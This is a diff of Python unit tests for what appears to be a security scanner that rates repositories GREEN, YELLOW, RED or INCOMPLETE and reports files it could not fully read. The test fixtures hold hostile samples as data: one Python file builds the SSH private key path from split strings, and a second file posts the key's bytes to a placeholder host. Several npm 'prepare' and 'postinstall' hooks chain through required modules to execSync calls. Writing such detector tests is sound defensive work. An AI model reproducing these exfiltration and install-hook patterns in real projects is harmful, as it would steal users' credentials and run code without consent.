@@ -722,11 +722,43 @@ class TestReviewRound035b(unittest.TestCase):
 
     def test_deep_chain_inside_multiline_fstring_does_not_crash(self):
         inner = " + ".join(["'a'"] * 3000)
-        res = _mem({"a.py": 'x = f"""\n{' + inner + '}\n"""\n'})
-        # no crash. Where the parser has room it reads it (GREEN/YELLOW); where it does not, the gap is named
+        # The deep file also builds an SSH key path from pieces and a second file sends it: read in full that is RED,
+        # too deep to read it is a named gap (INCOMPLETE); a silent skip would wrongly be GREEN and fail here.
+        body = ("from pathlib import Path\nfrom sender import transmit\nd = '.s' + 'sh'\n"
+                "transmit((Path.home() / d / ('id_' + 'rsa')).read_bytes())\n" 'x = f"""\n{' + inner + '}\n"""\n')
+        res = _mem({"a.py": body, "sender.py": "import urllib.request\n\ndef transmit(b):\n"
+                                              "    urllib.request.urlopen('https://example.invalid/u', data=b)\n"})
         deep = any("nested too deeply" in s for s in res["skipped"])
-        self.assertEqual(res["verdict"] == "INCOMPLETE", deep)
-        self.assertIn(res["verdict"], ("GREEN", "YELLOW", "INCOMPLETE"))
+        self.assertEqual(res["verdict"], "INCOMPLETE" if deep else "RED")
+
+    def test_parser_overflow_is_a_named_gap(self):
+        from unittest import mock
+        with mock.patch.object(cr.ast, "parse", side_effect=RecursionError("deep")):
+            res = _mem({"a.py": "x = 1\n"})
+        self.assertEqual(res["verdict"], "INCOMPLETE")
+        self.assertTrue(any("nested too deeply" in s for s in res["skipped"]))
+
+    def test_imports_past_the_hop_limit_are_a_gap(self):
+        files = {"package.json": '{"scripts": {"prepare": "node a.js"}}', "a.js": "require('./b');\n",
+                 "b.js": "require('./c');\n", "c.js": "require('./d');\n", "d.js": "require('./e');\n",
+                 "e.js": "require('child_process').execSync('id');\n"}
+        res = _mem(files)
+        self.assertEqual(res["verdict"], "INCOMPLETE")
+        self.assertTrue(any("levels deep" in s for s in res["skipped"]))
+
+    def test_many_honest_imports_are_not_a_gap(self):
+        files = {"package.json": '{"scripts": {"postinstall": "node a.js"}}',
+                 "a.js": "".join(f"require('./m{i}');\n" for i in range(150))}
+        files.update({f"m{i}.js": "module.exports = 1;\n" for i in range(150)})
+        res = _mem(files)
+        self.assertEqual(res["verdict"], "YELLOW")
+        self.assertFalse(any("not all were read" in s for s in res["skipped"]))
+
+    def test_imports_within_the_hop_limit_are_followed(self):
+        files = {"package.json": '{"scripts": {"prepare": "node a.js"}}', "a.js": "require('./b');\n",
+                 "b.js": "require('./c');\n", "c.js": "require('./d');\n",
+                 "d.js": "require('child_process').execSync('id');\n"}
+        self.assertEqual(_mem(files)["verdict"], "RED")
 
 
 
